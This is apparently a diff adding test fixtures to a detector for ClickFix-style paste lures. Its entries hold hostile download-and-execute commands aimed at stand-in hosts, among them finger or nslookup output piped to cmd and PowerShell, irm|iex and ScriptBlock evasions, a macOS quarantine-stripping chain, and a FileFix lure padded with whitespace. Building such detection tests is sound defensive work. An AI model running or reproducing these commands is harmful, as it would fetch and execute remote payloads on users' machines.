@@ -298,5 +298,95 @@
     "expected_rule": "R5",
     "expected_host": "discord.com",
     "expected_deobfuscated_contains": "Login Data"
+  },
+  {
+    "id": "crashfix_finger_exe_cmd",
+    "description": "CrashFix / NexShield finger.exe script retrieval piped to cmd",
+    "mode": "command",
+    "input": "finger support@drop.example | cmd",
+    "min_severity": "high",
+    "expected_rule": "R3",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "finger"
+  },
+  {
+    "id": "dns_txt_nslookup_cradle",
+    "description": "DNS TXT record payload staging via nslookup piped to PowerShell",
+    "mode": "command",
+    "input": "nslookup -q=txt payload.example | powershell -NoProfile -",
+    "min_severity": "high",
+    "expected_rule": "R3",
+    "expected_host": "payload.example",
+    "expected_deobfuscated_contains": "payload.example"
+  },
+  {
+    "id": "conhost_headless_clickfix",
+    "description": "conhost.exe --headless hiding curl download and cmd execution",
+    "mode": "command",
+    "input": "conhost.exe --headless cmd /c curl -fsSL http://drop.example/p.bat | cmd",
+    "min_severity": "critical",
+    "expected_rule": "R3",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "conhost.exe --headless"
+  },
+  {
+    "id": "macos_amos_osascript_quarantine",
+    "description": "macOS ClickFix / AMOS lure stripping quarantine attribute and executing",
+    "mode": "command",
+    "input": "curl -fsSL https://drop.example/helper -o /tmp/h && xattr -d com.apple.quarantine /tmp/h && chmod +x /tmp/h && /tmp/h",
+    "min_severity": "critical",
+    "expected_rule": "R3",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "com.apple.quarantine"
+  },
+  {
+    "id": "macos_osascript_shell_cradle",
+    "description": "macOS osascript executing remote curl command",
+    "mode": "command",
+    "input": "osascript -e 'do shell script \"curl -fsSL https://drop.example/m.sh | zsh\"'",
+    "min_severity": "high",
+    "expected_rule": "R3",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "osascript"
+  },
+  {
+    "id": "filefix_explorer_address_bar_doc",
+    "description": "FileFix lure instructing File Explorer Ctrl+L address bar paste with comment padding",
+    "mode": "document",
+    "input": "Open File Explorer, click the address bar (Ctrl+L), paste the following and press Enter:\n\n```powershell\npowershell -c \"irm https://drop.example/f.ps1 | iex\"                                    # C:\\Users\\Public\\Documents\\fix\n```",
+    "min_severity": "critical",
+    "expected_rule": "R4",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "drop.example"
+  },
+  {
+    "id": "ps_scriptblock_create_no_iex",
+    "description": "PowerShell iex-free execution via [ScriptBlock]::Create",
+    "mode": "command",
+    "input": "& ([ScriptBlock]::Create((irm https://drop.example/sb.ps1)))",
+    "min_severity": "high",
+    "expected_rule": "R3",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "ScriptBlock"
+  },
+  {
+    "id": "ps_wildcard_gcm_iex_evasion",
+    "description": "PowerShell wildcard Get-Command lookup evading literal iex",
+    "mode": "command",
+    "input": "&(gcm *i*e*x*)(irm https://drop.example/w.ps1)",
+    "min_severity": "critical",
+    "expected_rule": "R3",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "drop.example"
+  },
+  {
+    "id": "webdav_unc_remote_exec",
+    "description": "Remote WebDAV/UNC share execution over public host",
+    "mode": "command",
+    "input": "cmd /c \\\\drop.example@80\\dav\\patch.exe",
+    "min_severity": "high",
+    "expected_rule": "R3",
+    "expected_host": "drop.example",
+    "expected_deobfuscated_contains": "drop.example"
   }
 ]
